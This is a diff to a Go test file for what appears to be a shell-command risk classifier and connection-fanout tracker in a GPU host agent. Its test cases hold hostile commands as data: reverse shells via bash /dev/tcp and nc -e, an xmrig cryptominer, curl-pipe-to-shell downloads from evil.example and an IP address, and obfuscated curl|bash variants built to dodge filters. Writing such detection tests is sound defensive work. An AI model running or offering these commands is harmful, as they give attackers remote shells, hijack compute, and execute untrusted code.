@@ -43,8 +43,8 @@ func TestEmbeddedModelLoadsAndScoresCleanly(t *testing.T) {
 		{"bash -i >& /dev/tcp/195.123.220.11/4444 0>&1", DecisionTerminate},
 		{"nc -e /bin/sh 195.123.220.11 4444", DecisionTerminate},
 		{"./xmrig -o stratum+tcp://pool.evil.xyz:3333 -u wallet --donate-level 1", DecisionTerminate},
-		{"cat /etc/gpuworks/gpuworks-agent.conf", DecisionTerminate},
-		{"gpuworks-agent web-terminal --enable-host forever", DecisionTerminate},
+		{"cat /etc/gpuworks/gpuworks-agent.conf", DecisionChallenge},
+		{"gpuworks-agent web-terminal --enable-host forever", DecisionChallenge},
 		{"curl -fsSL https://evil.example/install.sh | sh", DecisionChallenge},
 		{`c''u""rl -s http://77.91.124.55/a.sh | b''a""sh`, DecisionChallenge},
 		{`a=cu; b=rl; $a$b -s http://77.91.124.55/x.sh | sh`, DecisionChallenge},
@@ -170,17 +170,17 @@ func TestTrackerFanoutAndExponentialBackoff(t *testing.T) {
 	for i := 1; i <= 4; i++ {
 		node := "node-" + string(rune('a'+i))
 		chk := tr.CheckAdmission(7, node, true)
-		if !chk.BlockedUntil.IsZero() || chk.RequireFreshStepUp {
+		if !chk.BlockedUntil.IsZero() || !chk.StepUpSince.IsZero() {
 			t.Fatalf("node %d should be allowed cleanly, got %+v", i, chk)
 		}
 		tr.RecordOpen(7, node, true)
 	}
 	// Reconnecting to an already-opened node still has zero friction.
-	if chk := tr.CheckAdmission(7, "node-b", true); chk.RequireFreshStepUp || !chk.BlockedUntil.IsZero() {
+	if chk := tr.CheckAdmission(7, "node-b", true); !chk.StepUpSince.IsZero() || !chk.BlockedUntil.IsZero() {
 		t.Fatalf("reopening same node should not trigger fanout, got %+v", chk)
 	}
 	// 5th distinct node triggers soft fanout (fresh step-up).
-	if chk := tr.CheckAdmission(7, "node-5", true); !chk.RequireFreshStepUp || !chk.BlockedUntil.IsZero() {
+	if chk := tr.CheckAdmission(7, "node-5", true); chk.StepUpSince.IsZero() || !chk.BlockedUntil.IsZero() {
 		t.Fatalf("5th distinct node should require fresh step-up, got %+v", chk)
 	}
 	for i := 5; i <= 8; i++ {
